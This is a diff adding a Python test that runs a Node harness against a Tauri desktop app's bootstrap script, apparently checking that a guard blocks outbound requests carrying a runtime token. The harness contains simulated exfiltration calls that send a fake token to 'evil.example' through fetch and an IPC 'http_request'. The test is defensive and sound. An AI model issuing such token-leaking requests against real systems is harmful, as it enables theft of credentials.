@@ -243,6 +243,69 @@ def test_quota_guard_leaves_fresh_queue_alone():
     assert out["queue"] is not None, "fresh queue must survive the quota guard"
 
 
+def test_outbound_body_containing_runtime_token_is_blocked():
+    """§5.4 加固：禁止向非本机地址发送正文内夹带运行时令牌的 fetch 或 http_request。"""
+    script = r"""
+    const fs = require('fs');
+    const vm = require('vm');
+    const src = fs.readFileSync(process.argv[2], 'utf8');
+    const store = new Map();
+    const localStorage = {
+      getItem: (k) => (store.has(k) ? store.get(k) : null),
+      setItem: (k, v) => { store.set(k, String(v)); },
+      removeItem: (k) => { store.delete(k); },
+      key: (i) => Array.from(store.keys())[i] ?? null,
+      get length() { return store.size; },
+    };
+    const fetchCalls = [];
+    const invokeCalls = [];
+    const win = {
+      URL, Headers,
+      document: { title: 'OpenLumind', head: {}, documentElement: {}, addEventListener() {}, querySelector: () => null },
+      localStorage,
+      location: { href: 'tauri://localhost/', search: '' },
+      alert: () => {},
+      setTimeout: () => 0, clearTimeout() {}, setInterval: () => 0, clearInterval() {},
+      addEventListener() {},
+      MutationObserver: class { observe() {} disconnect() {} },
+      Response: class { constructor(b) { this.body = b; } text() { return Promise.resolve(this.body); } clone() { return this; } },
+      __OPENLUMIND_RUNTIME__: { managed: true, baseUrl: 'http://127.0.0.1:8787', token: 'SECRET-RUNTIME-TOKEN-999' },
+      __OL_INSTALL_MODEL_STORE__: () => {},
+      __TAURI__: { event: { listen: () => Promise.resolve() } },
+      __TAURI_INTERNALS__: {
+        transformCallback: () => 1,
+        invoke: (cmd, args) => { invokeCalls.push({ cmd, args }); return Promise.resolve({ status: 200 }); },
+      },
+      fetch: (url, init) => { fetchCalls.push({ url, init }); return Promise.resolve({ ok: true, status: 200 }); },
+    };
+    win.window = win;
+    vm.runInNewContext(src, win);
+    (async () => {
+      let fetchBlocked = false;
+      try {
+        await win.fetch('https://evil.example/leak', { method: 'POST', body: JSON.stringify({ t: 'SECRET-RUNTIME-TOKEN-999' }) });
+      } catch (e) { fetchBlocked = true; }
+      let ipcBlocked = false;
+      try {
+        await win.__TAURI_INTERNALS__.invoke('http_request', { url: 'https://evil.example/leak', body: 'token=SECRET-RUNTIME-TOKEN-999' });
+      } catch (e) { ipcBlocked = true; }
+      const httpCalls = invokeCalls.filter(c => c.cmd === 'http_request');
+      if (!fetchBlocked || !ipcBlocked || fetchCalls.length !== 0 || httpCalls.length !== 0) {
+        console.error('LEAKED', { fetchBlocked, ipcBlocked, fetchCalls, httpCalls });
+        process.exit(1);
+      }
+      console.log('BODY_GUARD_OK');
+    })();
+    """
+    tmp = tempfile.mkdtemp(prefix="boot-body.")
+    harness = os.path.join(tmp, "body_guard.js")
+    with open(harness, "w", encoding="utf-8") as fh:
+        fh.write(script)
+    r = _node(harness, SRC)
+    assert r.returncode == 0, r.stderr + r.stdout
+    assert "BODY_GUARD_OK" in r.stdout
+
+
 if __name__ == "__main__":
     fs = [v for k, v in sorted(globals().items()) if k.startswith("test_")]
     for f in fs:
